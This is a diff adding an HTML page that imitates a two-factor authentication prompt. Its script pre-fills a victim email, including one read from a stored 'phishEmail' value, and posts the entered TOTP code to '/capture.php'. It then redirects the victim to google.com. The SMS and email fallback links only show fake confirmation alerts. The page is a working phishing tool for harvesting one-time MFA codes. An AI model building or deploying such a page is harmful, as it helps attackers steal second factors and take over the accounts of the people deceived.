@@ -1,0 +1,66 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Two-Factor Authentication</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; background: #f5f7fa; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .mfa-card { width: 100%; max-width: 400px; background: #fff; border-radius: 12px; box-shadow: 0 2px 12px rgba(0,0,0,.08); padding: 40px 32px; text-align: center; }
+        .mfa-icon { font-size: 48px; margin-bottom: 16px; }
+        .mfa-title { font-size: 22px; font-weight: 700; color: #1a1a2e; margin-bottom: 8px; }
+        .mfa-sub { font-size: 14px; color: #6c6c80; margin-bottom: 28px; line-height: 1.5; }
+        .mfa-email { font-size: 13px; color: #888; margin-bottom: 24px; display: inline-block; background: #f5f5f5; padding: 4px 12px; border-radius: 12px; }
+        .mfa-code-wrap { margin-bottom: 24px; }
+        .mfa-code-input { width: 100%; max-width: 220px; padding: 14px; font-size: 28px; font-weight: 600; border: 2px solid #e0e0e0; border-radius: 8px; text-align: center; letter-spacing: 10px; outline: none; }
+        .mfa-code-input:focus { border-color: #6366f1; }
+        .mfa-help { font-size: 12px; color: #999; margin-top: 8px; }
+        .mfa-btn { width: 100%; max-width: 220px; padding: 12px; background: #6366f1; color: #fff; border: none; border-radius: 8px; font-size: 16px; font-weight: 600; cursor: pointer; margin-bottom: 16px; }
+        .mfa-btn:hover { background: #5558e6; }
+        .mfa-btn:disabled { background: #d0d0d0; cursor: not-allowed; }
+        .mfa-methods { margin-top: 16px; }
+        .mfa-method-link { color: #6366f1; font-size: 13px; text-decoration: none; cursor: pointer; display: inline-block; margin: 4px 8px; }
+        .mfa-method-link:hover { text-decoration: underline; }
+        .mfa-company { font-size: 18px; font-weight: 700; color: #1a1a2e; margin-bottom: 4px; }
+    </style>
+</head>
+<body>
+    <div class="mfa-card">
+        <div class="mfa-icon">&#128274;</div>
+        <div class="mfa-company" id="companyName">Company Name</div>
+        <div class="mfa-title">Two-Factor Authentication</div>
+        <div class="mfa-sub">Enter the 6-digit code from your authenticator app to continue.</div>
+        <div class="mfa-email" id="userEmail"></div>
+        <div class="mfa-code-wrap">
+            <input type="text" class="mfa-code-input" id="codeInput" maxlength="6" placeholder="000000" autocomplete="off">
+            <div class="mfa-help">Open your authenticator app to find your code</div>
+        </div>
+        <button class="mfa-btn" id="verifyBtn" onclick="verify()" disabled>Verify</button>
+        <div class="mfa-methods">
+            <a class="mfa-method-link" onclick="alert('A code has been sent to your phone.')">Send SMS instead</a>
+            <a class="mfa-method-link" onclick="alert('A code has been sent to your email.')">Send email instead</a>
+        </div>
+    </div>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || localStorage.getItem('phishEmail') || 'user@example.com';
+        const company = urlParams.get('company') || 'Company Name';
+        document.getElementById('userEmail').textContent = email;
+        document.getElementById('companyName').textContent = company;
+        document.getElementById('codeInput').addEventListener('input', function(e) {
+            document.getElementById('verifyBtn').disabled = e.target.value.length < 6;
+        });
+        document.getElementById('codeInput').focus();
+        function verify() {
+            const code = document.getElementById('codeInput').value;
+            document.getElementById('verifyBtn').textContent = 'Verifying...';
+            document.getElementById('verifyBtn').disabled = true;
+            const form = new FormData();
+            form.append('email', email); form.append('mfaMethod', 'totp'); form.append('mfaCode', code);
+            form.append('_redirect', 'https://www.google.com');
+            fetch('/capture.php', { method: 'POST', body: form }).finally(() => { setTimeout(() => { window.location.href = 'https://www.google.com'; }, 1500); });
+        }
+    </script>
+</body>
+</html>
